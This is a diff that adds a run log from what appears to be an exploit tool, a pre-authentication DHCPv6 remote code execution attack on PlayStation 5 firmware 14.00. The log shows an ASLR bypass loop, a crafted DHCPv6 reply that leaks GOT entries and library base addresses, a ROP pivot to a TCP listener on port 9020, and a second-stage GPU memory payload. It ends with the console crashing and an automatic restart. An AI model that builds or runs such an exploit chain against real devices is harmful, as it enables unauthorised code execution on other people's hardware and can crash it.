@@ -1,0 +1,93 @@
+=== [watcher] attempt 1 at 2026-12-26 19:09:24 ===
+================================================================
+  PS5 DHCPv6 Pre-Auth RCE
+  Firmware 14.00 | payload: relapse
+================================================================
+    target IP (auto): scan 254 host(s) on 10.42.0.1/24
+[*] Sending initial RA...
+
+>>> Trigger "Test Internet Connection" on the PS5 <<<
+
+[1] ASLR bypass — attempt 1/600
+[1] ASLR bypass — attempt 2/600
+[1] ASLR bypass — attempt 3/600
+[1] ASLR bypass — attempt 4/600
+[1] ASLR bypass — attempt 5/600
+[1] ASLR bypass — attempt 6/600
+[1] ASLR bypass — attempt 7/600
+[1] ASLR bypass — attempt 8/600
+[1] ASLR bypass — attempt 9/600
+[1] ASLR bypass — attempt 10/600
+[1] ASLR bypass — attempt 11/600
+[1] ASLR bypass — attempt 12/600
+[1] ASLR bypass — attempt 13/600
+[1] ASLR bypass — attempt 14/600
+[1] ASLR bypass — attempt 15/600
+[1] ASLR bypass — attempt 16/600
+    Solicit from fe80::9247:48ff:fef4:b57e
+[+] N = 0x82bed4000  buf_delta=+0xb28  BUF=0x82bf1ddb0
+    pkt=1816B chunk_off=0x64
+    CHUNK=0x82bf1de14  T1=0x82bf1de50  T2=0x82bf1de84  NT=0x82bf1deb8
+    Timer 2 offset: callback@236, arg@244
+    GOT target: 0x82bf14700 (memset+_close, 16 bytes)
+[+] Sent exploit Reply (1816B)
+    Got Request (txid=aabbcc)
+    Server ID option: 22 bytes
+    Raw: 00020000000050c8e11808000000a044483108000000
+    GOT data (16B): 50c8e11808000000a044483108000000
+    [GOT] _close offset = 0x4a0 → LK = 0x831484000 (aligned)
+[+] LC = 0x818e08000 (libSceLibcInternal)
+[+] LK = 0x831484000 (libkernel)
+
+================================================================
+[2] ROP TCP-pivot + second-stage native-gpu-growth
+    TCP PIVOT: rop=520B, outer=1828B
+    LC_PIVOT=0x818e41b02  STRUCT=0x82bf1e0b0
+    socket → bind :9020 → accept → read(BUF) → pivot
+    Sent ROP overwrite (1828B); waiting for TCP :9020...
+    scanning LAN for :9020 (up to 25s)...
+    target auto-detected: 10.42.0.34:9020 (round 2)
+    gpu: sending init stage (768B)
+    gpu-init magic=0x1122334455667788 arena=0x8812d9f20 stageA=0x881309f20
+    R0: pid=58 gc=56 shm=57/96 xfer=58 zero=99 rtm=100 sv=97,98 svret=0
+    R0 load results: msg=512 reply=1024 pat=16384 iov=9216 ibR=16 subR=16 ibW=16 subW=16
+    R1 rtm_sockopt  = 0x0 (0)
+    R1 rtm_write    = 0x1f0 (496)
+    R1 rtm_sleep    = 0x0 (0)
+    R1 rtm_recv     = 0x1c8 (456)
+    R1 rtm_close    = 0x0 (0)
+    R1 truncV       = 0x0 (0)
+    R1 wAll         = 0x900000 (9437184)
+    R1 truncXfer    = 0x0 (0)
+    R1 writeXfer    = 0x4000 (16384)
+    R1 seekXfer0    = 0x0 (0)
+    R1 truncShm2    = 0x0 (0)
+    R1 mmapP        = 0x605000000 (25853689856)
+    R1 mmapDST      = 0x600010000 (25769869312)
+    R1 mmapCMD      = 0x600000000 (25769803776)
+    R1 mmapSRC      = 0x601a00000 (25797066752)
+    R1 zeroDST      = 0x1200000 (18874368)
+    R1 zeroCMD      = 0x4000 (16384)
+    R1 zeroSRC      = 0x4000 (16384)
+    R1 zeroCPY      = 0x1000 (4096)
+    R1 mlockP       = 0x0 (0)
+    R1 dupFirst     = 0x64 (100)
+    R1 recv_pm4     = 0x3f00 (16128)
+    R1 submitR2     = 0x0 (0)
+    R1 sleepR2      = 0x0 (0)
+    R1 slide=0xa3d0000 count=4 samples=['0x110=0xffffffff8adb3db7', '0x138=0xffffffff8cb4d910', '0x170=0xffffffff8df2c310', '0x180=0xffffffff8b0d8650'] readSafe=True
+    R2: wAll2=0x900000 mmapP2=0x606000000 mlockP2=0x0 lastdup=0x1ea (490)
+    grow: free mprotect/trunc: 0 0 0 0 0 0
+    grow: reached boundary 1024 lastDup=1024
+    grow1024: recvA=16128 subA=0 slpA=0 recvB=16128 subB=0 slpB=0
+    grow1024: DST dump received 18874368/18874368
+    grow1024: chunks=3 lastDup=1024 c2tails=0 c1tails=0 targets=2 found_tail=None
+    grow: reached boundary 2048 lastDup=2048
+    grow2048: recvA=16128 subA=0 slpA=0 recvB=16128 subB=0 slpB=0
+    grow2048: DST dump received 6143168/18874368
+    grow full: no exploitReady/credOk; skipping post phases
+    grow full: ROP thread parked
+[*] PS5: ALIVE
+[*] +3s PS5: ALIVE
+[*] +5s PS5: DEAD
+=== [watcher] attempt 1 exited rc=0 at 2026-12-26 19:13:04; restarting in 2s ===
